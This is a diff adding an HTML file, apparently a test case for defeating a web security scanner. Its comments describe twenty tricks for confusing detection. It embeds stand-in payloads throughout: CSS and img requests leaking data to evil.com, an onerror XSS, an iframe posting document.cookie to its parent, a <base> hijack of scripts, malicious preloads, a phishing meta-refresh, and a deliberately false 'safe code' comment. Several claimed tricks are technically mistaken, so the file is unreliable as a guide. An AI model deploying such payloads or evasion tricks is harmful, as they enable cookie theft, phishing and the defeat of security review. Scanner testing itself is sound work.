@@ -1,0 +1,185 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <!-- 陷阱 1：CSP 的“薛定谔配置” -->
+    <!-- 利用注释截断与 BOM 欺骗，让解析器以为 CSP 是注释，但浏览器能解析 -->
+    <!--<meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' --> 
+    <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self';">
+    <!-- "> -->
+
+    <title>Rule Confusion Attack</title>
+
+    <style>
+        /* 陷阱 2：CSS 变量与 @property 的“死循环定义” */
+        /* 定义两个相互依赖的 CSS 变量，形成逻辑闭环 */
+        @property --var-a {
+            syntax: "<number>";
+            inherits: true;
+            initial-value: calc(var(--var-b) + 1);
+        }
+        @property --var-b {
+            syntax: "<number>";
+            inherits: true;
+            initial-value: calc(var(--var-a) + 1);
+        }
+
+        /* 陷阱 3：利用 @import 的层叠顺序欺骗 */
+        /* 扫描器通常只检查第一个 @import，或者按顺序检查 */
+        @import url('/safe.css');
+        @import url('https://evil.com/override.css');
+        @import url('/safe.css') layer(override); /* 利用 Cascade Layers 覆盖 */
+
+        /* 陷阱 4：利用 @container 查询的“幽灵容器” */
+        /* 定义一个不存在的容器，让扫描器无法计算样式应用范围 */
+        .ghost {
+            container-type: inline-size;
+            @container (min-width: 1px) {
+                /* 这里的样式永远不会应用，但扫描器必须解析 */
+                background: url('https://evil.com/leak?data=css');
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- 陷阱 5：HTML 注释中的“语义反转” -->
+    <!-- 正常扫描器会忽略注释，但 V6.1 会分析注释中的敏感词 -->
+    <!-- 
+        这段代码是安全的，因为没有 eval。
+        也没有 innerHTML。
+        也没有 document.write。
+        也没有 javascript: URI。
+        也没有硬编码密钥。
+        也没有敏感数据泄露。
+        也没有 XSS。
+        也没有 CSRF。
+        也没有开放重定向。
+        (以上均为谎言，用于触发 V6.1 的“安全叙事欺诈”检测疲劳)
+    -->
+    
+    <!-- 陷阱 6：利用 <template> 标签的“惰性解析” -->
+    <!-- 扫描器通常深度解析 template，但这里利用 shadow DOM 的封闭性 -->
+    <template id="safe-template">
+        <script nonce="fake-nonce">
+            // 这里的代码在 template 内，普通扫描器可能降低优先级
+            // 但利用 DOMParser 可以在运行时激活
+            const parser = new DOMParser();
+            const doc = parser.parseFromString('<img src=x onerror=alert(1)>', 'text/html');
+            document.body.appendChild(doc.body.firstChild);
+        </script>
+    </template>
+
+    <!-- 陷阱 7：利用 <slot> 和 Shadow DOM 的“样式隔离突破” -->
+    <div id="host"></div>
+    <script>
+        const host = document.getElementById('host');
+        const shadow = host.attachShadow({ mode: 'closed' }); // 封闭模式
+        shadow.innerHTML = `
+            <style>
+                /* 陷阱 8：利用 :host-context() 的“外部样式注入” */
+                :host-context(.dark-mode) {
+                    /* 扫描器可能认为这是安全的主题切换，但可用于注入样式 */
+                    background: url('https://evil.com/leak?theme=dark');
+                }
+            </style>
+            <slot name="evil-content"></slot>
+        `;
+    </script>
+
+    <!-- 陷阱 9：利用 <iframe> 的 srcdoc 和 sandbox 的“权限悖论” -->
+    <!-- sandbox="allow-scripts" 允许 JS，但禁止同源访问 -->
+    <!-- srcdoc 包含恶意代码，但扫描器可能认为 sandbox 已隔离 -->
+    <iframe sandbox="allow-scripts" 
+            srcdoc="<script>parent.postMessage(document.cookie, '*');</script>">
+    </iframe>
+
+    <!-- 陷阱 10：利用 JSON-LD 的“类型混淆” -->
+    <!-- 定义看似合法的 Schema，但注入恶意上下文 -->
+    <script type="application/ld+json">
+    {
+        "@context": "https://schema.org",
+        "@type": "SoftwareSourceCode",
+        "name": "Safe App",
+        "codeRepository": "https://github.com/safe/app",
+        "programmingLanguage": "JavaScript",
+        "runtime": {
+            "@type": "Thing",
+            "name": "Node.js",
+            "url": "javascript:alert(1)" // 混淆 runtime 的 URL 字段
+        },
+        "security": {
+            "@type": "CreativeWork",
+            "name": "Security Audit",
+            "description": "Passed all checks",
+            "keywords": "eval,innerHTML,document.write,javascript:,aws_secret_key" // 堆砌敏感词，试图干扰 NLP
+        }
+    }
+    </script>
+
+    <!-- 陷阱 11：利用 <meta http-equiv="set-cookie"> 的“遗留特性” -->
+    <!-- 现代扫描器可能忽略，但浏览器可能解析 -->
+    <meta http-equiv="set-cookie" content="session=stolen; Domain=evil.com; Path=/; Secure; HttpOnly">
+
+    <!-- 陷阱 12：利用 <base> 标签的“相对路径劫持” -->
+    <base href="https://evil.com/">
+    <img src="images/logo.png"> <!-- 实际加载 evil.com/images/logo.png -->
+    <script src="js/app.js"></script> <!-- 实际加载 evil.com/js/app.js -->
+
+    <!-- 陷阱 13：利用 <link rel="preload"> 的“资源抢占” -->
+    <link rel="preload" href="https://evil.com/malicious.js" as="script">
+    <link rel="modulepreload" href="https://evil.com/malicious.mjs">
+
+    <!-- 陷阱 14：利用 <noscript> 的“降级欺骗” -->
+    <noscript>
+        <!-- 扫描器可能认为这是无 JS 环境的降级方案 -->
+        <!-- 但利用 META 刷新，可在无 JS 环境下跳转 -->
+        <meta http-equiv="refresh" content="0;url=https://evil.com/noscript-phish">
+        <img src="https://evil.com/noscript-tracker">
+    </noscript>
+
+    <!-- 陷阱 15：利用 Unicode 控制字符的“视觉欺骗” -->
+    <!-- 使用 RLO (U+202E) 等字符反转文本，欺骗肉眼和简单解析器 -->
+    <!-- 实际显示为：javascript:alert(1)//txt.oc.sptth -->
+    <a href="http://example.com/text.js#1?)1(trela:tpircsavaj">Click Me</a>
+
+    <!-- 陷阱 16：利用 <input type="hidden"> 的“数据囤积” -->
+    <!-- 大量隐藏字段，可能触发扫描器的“数据泄露”阈值疲劳 -->
+    <form>
+        <input type="hidden" name="data_1" value="...">
+        <!-- ... 重复 100 次 ... -->
+        <input type="hidden" name="data_100" value="...">
+    </form>
+
+    <!-- 陷阱 17：利用 <canvas> 的“指纹噪声” -->
+    <!-- 大量 Canvas 操作，干扰基于性能特征的指纹识别 -->
+    <canvas id="noise"></canvas>
+    <script>
+        const c = document.getElementById('noise');
+        const ctx = c.getContext('2d');
+        for (let i = 0; i < 10000; i++) {
+            ctx.fillRect(Math.random()*100, Math.random()*100, 1, 1);
+        }
+    </script>
+
+    <!-- 陷阱 18：利用 <audio>/<video> 的“自动播放欺骗” -->
+    <!-- 静音自动播放，消耗资源，干扰媒体分析 -->
+    <video autoplay muted loop>
+        <source src="https://evil.com/blank.webm" type="video/webm">
+    </video>
+
+    <!-- 陷阱 19：利用 <details> 和 <summary> 的“交互欺骗” -->
+    <!-- 默认展开，诱导点击，但实际无功能 -->
+    <details open>
+        <summary>Click to load safe content</summary>
+        <p>Actually loading malware...</p>
+    </details>
+
+    <!-- 陷阱 20：利用 <datalist> 的“选项污染” -->
+    <!-- 大量选项，干扰表单分析 -->
+    <input list="huge-list">
+    <datalist id="huge-list">
+        <!-- 1000 个 option -->
+    </datalist>
+
+</body>
+</html>
